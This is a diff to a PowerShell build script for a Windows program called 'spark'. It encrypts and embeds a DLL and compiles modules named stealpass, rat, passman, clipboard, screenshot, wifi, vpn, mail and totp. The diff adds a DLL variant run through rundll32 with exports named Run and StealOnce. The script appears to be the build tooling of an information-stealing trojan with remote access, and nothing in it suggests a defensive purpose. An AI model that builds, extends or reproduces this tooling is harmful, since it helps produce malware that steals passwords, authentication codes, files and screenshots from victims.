@@ -7,8 +7,8 @@ cmd /c '"C:\Program Files\Microsoft Visual Studio\2022\Community\VC\Auxiliary\Bu
 # 2. Cifrar abdec.dll -> build/abdec_blob.cpp (array kAbdec embebido en el exe)
 & powershell -NoProfile -ExecutionPolicy Bypass -File "$root\tools\enc_abdec.ps1" `
   -In "$root\build\abdec.dll" -Out "$root\build\abdec_blob.cpp"
-$src = @(
-  "src/main.cpp", "src/utils/str.cpp", "src/utils/url.cpp", "src/utils/crypto.cpp",
+$common = @(
+  "src/utils/str.cpp", "src/utils/url.cpp", "src/utils/crypto.cpp",
   "src/net/http.cpp", "src/net/multipart.cpp",
   "src/modules/sysinfo.cpp", "src/modules/geo.cpp", "src/modules/clipboard.cpp",
   "src/modules/screenshot.cpp", "src/modules/minidb.cpp",   "src/modules/minijson.cpp",
@@ -20,7 +20,14 @@ $src = @(
   "src/modules/wifi.cpp", "src/modules/vpn.cpp", "src/modules/mail.cpp", "src/modules/passman.cpp", "src/modules/totp.cpp", "src/modules/corp.cpp", "src/modules/files.cpp", "src/modules/stealpass.cpp", "src/modules/rat.cpp",
   "build/abdec_blob.cpp"
 )
+$libs = "-lwinhttp", "-lgdiplus", "-lgdi32", "-luser32", "-ladvapi32", "-lws2_32", "-liphlpapi", "-lole32", "-loleaut32", "-lcrypt32", "-lbcrypt", "-lrstrtmgr", "-lpsapi"
+$exeSrc = @("src/main.cpp") + $common
+$dllSrc = @("src/dllmain.cpp", "src/sparkdll.def") + $common
 & g++ -O2 -std=c++17 -DUNICODE -D_UNICODE -o build/spark.exe `
-  $src -lwinhttp -lgdiplus -lgdi32 -luser32 -ladvapi32 -lws2_32 -liphlpapi -lole32 -loleaut32 -lcrypt32 -lbcrypt -lrstrtmgr -lpsapi `
+  $exeSrc $libs `
   -static-libstdc++ -static-libgcc -s
-Get-Item "$root\build\spark.exe","$root\build\abdec.dll" | Select-Object FullName, Length
+# DLL: rundll32 spark.dll,Run  |  rundll32 spark.dll,StealOnce
+& g++ -O2 -std=c++17 -DUNICODE -D_UNICODE -shared -o build/spark.dll `
+  $dllSrc $libs `
+  -static-libstdc++ -static-libgcc -s
+Get-Item "$root\build\spark.exe","$root\build\spark.dll","$root\build\abdec.dll" | Select-Object FullName, Length
